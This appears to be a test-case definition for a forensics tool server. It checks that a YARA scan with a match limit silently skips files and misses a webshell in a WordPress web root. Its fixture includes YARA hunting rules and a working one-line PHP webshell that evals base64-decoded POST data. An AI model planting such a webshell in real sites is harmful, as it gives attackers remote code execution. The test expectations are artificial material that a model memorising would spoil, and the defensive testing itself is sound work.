@@ -1,0 +1,100 @@
+# Matrix case P4117-108: yara_scan stops scanning files once `matches`
+# reaches `limit` (yara_scan.rs 28, 165-200: `if output.matches.len() >=
+# limit { break }` before each file and inside a file's rule loop) and
+# returns files_scanned, the files it got to, with no count of target files
+# and no note that files were left unscanned (YaraOutput 104-109). The
+# `limit` description itself says to lower it "when scanning a noisy
+# ruleset". The target is the web root of WEB-07 (WordPress): 40 files of
+# an old plugin that call base64_decode (licence and options code), and a
+# webshell dropped at wp-content/uploads/2024/03/thumb.php
+# (eval(base64_decode($_POST['c']))). The rules are two hunting rules: a
+# broad SUSP_PHP_Base64_Decode and WEBSHELL_PHP_Eval_Post. With limit 20 the
+# scan stops at 20 matches and 20 of 41 files; the webshell is only reported
+# by the comparison scan without a limit. The directory order yara_scan walks
+# (read_dir, unsorted) decides which files fall past the limit; in these runs
+# thumb.php was not among the first 20.
+case_id: P4117-108
+problem: P4117
+server: verdict-dfir
+variant: verdict-dfir-acada5c
+commit: acada5c6b91545639d5a470ba0d92c0e29e73063
+display: multi-call
+level: mcp
+realism: possible
+realism_ko: "넓게 잡는 헌팅 규칙은 정상 플러그인 코드에도 많이 걸린다. 설명도 이럴 때 limit을 낮추라고 권한다."
+coverage: full
+summary: "yara_scan with limit 20 over a WordPress web root of 41 PHP files stops after 20 matches with files_scanned 20, never scans the webshell wp-content/uploads/2024/03/thumb.php, and does not say that 21 files were left; the same scan without a limit reports files_scanned 41 and WEBSHELL_PHP_Eval_Post on thumb.php."
+summary_ko: "`yara_scan`이 limit에 닿으면 남은 파일을 검사하지 않고 멈춘다. 41개 중 20개만 보고, 웹셸은 검사하지 않았는데 그 사실을 알리지 않는다."
+symptom_ko: "`limit: 20`으로 부르면 matches 20개와 `files_scanned: 20`이 온다. 대상 파일은 41개인데 전체 수나 남은 파일이 있다는 표시가 없다. 웹셸 thumb.php는 결과에 없다. limit 없이 부르면 `files_scanned: 41`이고 thumb.php에 WEBSHELL_PHP_Eval_Post가 걸린다."
+expected_ko: "limit은 응답에 싣는 일치 수만 줄이고 검사는 끝까지 해야 한다. 멈춘다면 대상 파일 수와 남은 파일이 있다는 표시를 실어야 한다."
+impact_ko: "모델은 웹 루트 전체를 검사했다고 여길 수 있다. 웹셸 규칙이 하나도 걸리지 않았으니 웹셸이 없다고 판단한다."
+setup_ko: "WordPress 웹 서버 WEB-07의 웹 루트를 넣었다. 오래된 플러그인 파일 40개가 base64_decode를 쓴다. 업로드 폴더에는 공격자가 올린 웹셸 thumb.php가 있다. 헌팅 규칙 두 개로 검사한다."
+fixture:
+  - path: rules/hunting.yar
+    text: |
+      rule SUSP_PHP_Base64_Decode : php suspicious
+      {
+          meta:
+              description = "PHP file decoding base64 data"
+          strings:
+              $php = "<?php"
+              $b = "base64_decode(" nocase
+          condition:
+              $php at 0 and $b
+      }
+
+      rule WEBSHELL_PHP_Eval_Post : php webshell
+      {
+          meta:
+              description = "PHP eval of request data"
+          strings:
+              $e1 = /eval\s*\(\s*base64_decode\s*\(\s*\$_(POST|REQUEST|GET)/ nocase
+          condition:
+              $e1
+      }
+  - path: WEB-07/var/www/html/wp-content/plugins/legacy-forms/includes/class-lf-field-{i}.php
+    repeat: 40
+    text: |
+      <?php
+      /**
+       * Legacy Forms field type {i}.
+       */
+      if ( ! defined( 'ABSPATH' ) ) { exit; }
+      class LF_Field_{i} extends LF_Field_Base {
+          public function load_options( $raw ) {
+              $opts = json_decode( base64_decode( $raw ), true );
+              return is_array( $opts ) ? $opts : array();
+          }
+      }
+  - path: WEB-07/var/www/html/wp-content/uploads/2024/03/thumb.php
+    text: |
+      <?php @eval(base64_decode($_POST['c'])); ?>
+steps:
+  - tool: yara_scan
+    note_ko: "결함 호출: 웹 루트를 limit 20으로 검사"
+    args:
+      case_id: 0d6e2b71-94c3-4a58-8f1e-7b3c2a9d5e10
+      target_path: ${EVIDENCE}/WEB-07/var/www/html
+      rules_path: ${EVIDENCE}/rules/hunting.yar
+      recursive: true
+      limit: 20
+  - tool: yara_scan
+    note_ko: "비교 호출: 같은 검사를 limit 없이"
+    args:
+      case_id: 0d6e2b71-94c3-4a58-8f1e-7b3c2a9d5e10
+      target_path: ${EVIDENCE}/WEB-07/var/www/html
+      rules_path: ${EVIDENCE}/rules/hunting.yar
+      recursive: true
+expect:
+  - step: 1
+    note_ko: "20번째 일치에서 멈추고 검사한 파일 수 20만 싣는다"
+    regex: '\],"files_scanned":20,"rules_compiled":1,"scan_errors":0\}$'
+  - step: 1
+    note_ko: "웹셸 thumb.php는 결과에 없다"
+    not_contains: "thumb.php"
+  - step: 1
+    note_ko: "남은 파일이나 잘림 표시가 없다"
+    not_regex: '(?i)truncat|remaining|files_total|skipped|limit'
+  - step: 2
+    note_ko: "limit 없이는 41개 파일을 검사하고 웹셸 규칙이 thumb.php에 걸린다"
+    regex: 'wp-content/uploads/2024/03/thumb\.php","rule_name":"WEBSHELL_PHP_Eval_Post"[\s\S]*"files_scanned":41,'
